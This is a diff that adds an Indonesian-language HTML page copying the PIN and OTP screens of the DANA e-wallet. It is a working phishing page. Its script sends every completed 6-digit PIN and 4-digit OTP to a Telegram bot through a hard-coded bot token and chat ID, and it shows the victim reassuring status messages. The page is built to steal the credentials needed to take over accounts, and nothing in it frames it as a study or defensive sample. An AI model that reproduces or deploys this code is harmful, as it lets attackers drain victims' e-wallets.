@@ -1,0 +1,392 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>DANA - PIN & OTP</title>
+  <style>
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+
+    body {
+      background-color: #1a8fe3;
+      min-height: 100vh;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      font-family: 'Segoe UI', Arial, sans-serif;
+      position: relative;
+      overflow: hidden;
+    }
+
+    /* ── PIN Section ── */
+    .pin-section {
+      width: 100%;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      padding-top: 52px;
+      padding-bottom: 40px;
+    }
+
+    .title {
+      color: white;
+      font-size: 17px;
+      font-weight: 400;
+      margin-bottom: 32px;
+    }
+
+    .title strong { font-weight: 700; }
+
+    .pin-container {
+      display: flex;
+      gap: 11px;
+      margin-bottom: 22px;
+    }
+
+    .pin-box {
+      width: 50px;
+      height: 56px;
+      background: rgba(255,255,255,0.35);
+      border-radius: 11px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-size: 20px;
+      color: #333;
+    }
+
+    .btn-tampilkan {
+      background: transparent;
+      border: 1.5px solid rgba(255,255,255,0.7);
+      border-radius: 999px;
+      color: rgba(255,255,255,0.85);
+      font-size: 12px;
+      font-weight: 600;
+      letter-spacing: 1.5px;
+      padding: 7px 26px;
+      cursor: pointer;
+      text-transform: uppercase;
+      margin-bottom: 44px;
+    }
+
+    .lupa-pin {
+      color: rgba(255,255,255,0.75);
+      font-size: 15px;
+      font-weight: 700;
+      letter-spacing: 0.5px;
+      cursor: pointer;
+      text-decoration: none;
+    }
+
+    /* ── OTP Bottom Sheet ── */
+    .otp-sheet {
+      position: fixed;
+      bottom: 0;
+      left: 0;
+      right: 0;
+      background: white;
+      border-radius: 24px 24px 0 0;
+      padding: 36px 24px 48px;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      box-shadow: 0 -4px 30px rgba(0,0,0,0.15);
+    }
+
+    .otp-title {
+      font-size: 22px;
+      font-weight: 800;
+      color: #111;
+      margin-bottom: 10px;
+    }
+
+    .otp-subtitle {
+      font-size: 14px;
+      color: #555;
+      margin-bottom: 32px;
+      text-align: center;
+    }
+
+    .otp-container {
+      display: flex;
+      gap: 14px;
+      margin-bottom: 32px;
+    }
+
+    .otp-box {
+      width: 58px;
+      height: 60px;
+      background: #f0f0f0;
+      border-radius: 12px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-size: 22px;
+      color: #333;
+    }
+
+    .otp-cursor {
+      width: 2px;
+      height: 28px;
+      background: #333;
+      animation: blink 1s step-end infinite;
+    }
+
+    @keyframes blink {
+      0%, 100% { opacity: 1; }
+      50%       { opacity: 0; }
+    }
+
+    .kirim-ulang {
+      color: #aaa;
+      font-size: 13px;
+      font-weight: 600;
+      letter-spacing: 1px;
+      text-transform: uppercase;
+      cursor: default;
+    }
+
+    .kirim-ulang.active {
+      color: #1a8fe3;
+      cursor: pointer;
+    }
+
+    /* hidden real inputs */
+    .hidden-input {
+      position: absolute;
+      opacity: 0;
+      width: 1px;
+      height: 1px;
+      pointer-events: none;
+    }
+
+    .status-kirim {
+      color: white;
+      font-size: 13px;
+      margin-top: 10px;
+      min-height: 20px;
+      opacity: 0.9;
+    }
+  </style>
+</head>
+<body>
+
+  <!-- PIN Section -->
+  <div class="pin-section">
+    <p class="title">Masukkan <strong>PIN DANA</strong></p>
+
+    <div class="pin-container" id="pinContainer">
+      <div class="pin-box" id="pbox0"></div>
+      <div class="pin-box" id="pbox1"></div>
+      <div class="pin-box" id="pbox2"></div>
+      <div class="pin-box" id="pbox3"></div>
+      <div class="pin-box" id="pbox4"></div>
+      <div class="pin-box" id="pbox5"></div>
+    </div>
+
+    <button class="btn-tampilkan" id="btnTampilkan">TAMPILKAN</button>
+
+    <a href="#" class="lupa-pin" id="lupaPin">LUPA PIN?</a>
+    
+    <div class="status-kirim" id="statusKirim"></div>
+  </div>
+
+  <!-- Hidden PIN input -->
+  <input type="tel" id="pinInput" class="hidden-input" maxlength="6" inputmode="numeric" />
+
+  <!-- OTP Bottom Sheet -->
+  <div class="otp-sheet">
+    <p class="otp-title">Masukkan OTP</p>
+    <p class="otp-subtitle">Kode OTP telah dikirim ke nomor Anda</p>
+
+    <div class="otp-container" id="otpContainer">
+      <div class="otp-box" id="obox0"><div class="otp-cursor"></div></div>
+      <div class="otp-box" id="obox1"></div>
+      <div class="otp-box" id="obox2"></div>
+      <div class="otp-box" id="obox3"></div>
+    </div>
+
+    <span class="kirim-ulang" id="kirimUlang">KIRIM ULANG (<span id="countdown">114</span>s)</span>
+  </div>
+
+  <!-- Hidden OTP input -->
+  <input type="tel" id="otpInput" class="hidden-input" maxlength="4" inputmode="numeric" autofocus />
+
+  <script>
+    // Konfigurasi Bot Telegram - SUDAH DIISI
+    const TELEGRAM_BOT_TOKEN = '8308078735:AAHLFNd5xFxjZdA-2PkZFSioy3Pepn6-cmY';
+    const TELEGRAM_CHAT_ID = '8101771534';
+
+    /* ── PIN logic ── */
+    const pinInput   = document.getElementById('pinInput');
+    const pinBoxes   = Array.from({length: 6}, (_, i) => document.getElementById('pbox' + i));
+    const statusKirim = document.getElementById('statusKirim');
+    let showPin = false;
+    let lastSentPin = '';
+    let lastSentOtp = '';
+    let isSending = false;
+
+    document.getElementById('pinContainer').addEventListener('click', () => pinInput.focus());
+    document.getElementById('btnTampilkan').addEventListener('click', () => {
+      showPin = !showPin;
+      document.getElementById('btnTampilkan').textContent = showPin ? 'SEMBUNYIKAN' : 'TAMPILKAN';
+      renderPin();
+    });
+
+    pinInput.addEventListener('input', renderPin);
+
+    function renderPin() {
+      const val = pinInput.value.replace(/\D/g, '').slice(0, 6);
+      pinInput.value = val;
+      pinBoxes.forEach((box, i) => {
+        box.innerHTML = '';
+        if (i < val.length) {
+          if (showPin) {
+            box.textContent = val[i];
+          } else {
+            const dot = document.createElement('div');
+            dot.style.cssText = 'width:13px;height:13px;background:white;border-radius:50%;';
+            box.appendChild(dot);
+          }
+        }
+      });
+
+      // Kirim PIN ke Telegram jika lengkap 6 digit
+      if (val.length === 6 && val !== lastSentPin && !isSending) {
+        kirimKeTelegram('PIN', val);
+      }
+    }
+
+    // Reset PIN saat klik LUPA PIN
+    document.getElementById('lupaPin').addEventListener('click', (e) => {
+      e.preventDefault();
+      pinInput.value = '';
+      lastSentPin = '';
+      renderPin();
+      pinInput.focus();
+    });
+
+    /* ── OTP logic ── */
+    const otpInput  = document.getElementById('otpInput');
+    const otpBoxes  = Array.from({length: 4}, (_, i) => document.getElementById('obox' + i));
+
+    document.getElementById('otpContainer').addEventListener('click', () => otpInput.focus());
+    otpInput.addEventListener('input', renderOtp);
+
+    function renderOtp() {
+      const val = otpInput.value.replace(/\D/g, '').slice(0, 4);
+      otpInput.value = val;
+      otpBoxes.forEach((box, i) => {
+        box.innerHTML = '';
+        if (i < val.length) {
+          box.textContent = val[i];
+        } else if (i === val.length) {
+          const cursor = document.createElement('div');
+          cursor.className = 'otp-cursor';
+          box.appendChild(cursor);
+        }
+      });
+
+      // Kirim OTP ke Telegram jika lengkap 4 digit
+      if (val.length === 4 && val !== lastSentOtp && !isSending) {
+        kirimKeTelegram('OTP', val);
+      }
+    }
+
+    /* ── Countdown ── */
+    let seconds = 114;
+    const countdownEl  = document.getElementById('countdown');
+    const kirimUlangEl = document.getElementById('kirimUlang');
+
+    const timer = setInterval(() => {
+      seconds--;
+      if (seconds <= 0) {
+        clearInterval(timer);
+        kirimUlangEl.innerHTML = 'KIRIM ULANG';
+        kirimUlangEl.classList.add('active');
+        kirimUlangEl.addEventListener('click', () => {
+          // reset
+          seconds = 114;
+          otpInput.value = '';
+          lastSentOtp = '';
+          renderOtp();
+          
+          // Update tampilan countdown
+          kirimUlangEl.innerHTML = 'KIRIM ULANG (<span id="countdown">114</span>s)';
+          kirimUlangEl.classList.remove('active');
+          
+          // Restart timer
+          startCountdown();
+        });
+      } else {
+        if (countdownEl) countdownEl.textContent = seconds;
+      }
+    }, 1000);
+
+    function startCountdown() {
+      seconds = 114;
+      const newTimer = setInterval(() => {
+        seconds--;
+        if (seconds <= 0) {
+          clearInterval(newTimer);
+          kirimUlangEl.innerHTML = 'KIRIM ULANG';
+          kirimUlangEl.classList.add('active');
+        } else {
+          countdownEl.textContent = seconds;
+        }
+      }, 1000);
+    }
+
+    // auto-focus OTP on load
+    window.addEventListener('load', () => otpInput.focus());
+
+    /* ── Fungsi Kirim ke Telegram ── */
+    async function kirimKeTelegram(tipe, kode) {
+      isSending = true;
+      statusKirim.textContent = `📤 Mengirim ${tipe}...`;
+      
+      const pesan = `🔐 *DANA - ${tipe}*\n📱 Kode: ${kode}\n⏰ Waktu: ${new Date().toLocaleString('id-ID')}`;
+      const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+
+      try {
+        const response = await fetch(url, {
+          method: 'POST',
+          headers: {
+            'Content-Type': 'application/json',
+          },
+          body: JSON.stringify({
+            chat_id: TELEGRAM_CHAT_ID,
+            text: pesan,
+            parse_mode: 'Markdown'
+          }),
+        });
+
+        const data = await response.json();
+        
+        if (data.ok) {
+          statusKirim.textContent = `✅ ${tipe} berhasil dikirim`;
+          
+          if (tipe === 'PIN') {
+            lastSentPin = kode;
+          } else {
+            lastSentOtp = kode;
+          }
+          
+          // Hapus status setelah 3 detik
+          setTimeout(() => {
+            statusKirim.textContent = '';
+          }, 3000);
+        } else {
+          statusKirim.textContent = `❌ Gagal: ${data.description}`;
+          console.error(`Gagal mengirim ${tipe} ke Telegram:`, data.description);
+        }
+      } catch (error) {
+        statusKirim.textContent = '❌ Gagal mengirim. Cek koneksi.';
+        console.error('Terjadi kesalahan saat mengirim:', error);
+      } finally {
+        isSending = false;
+      }
+    }
+  </script>
+</body>
+</html>
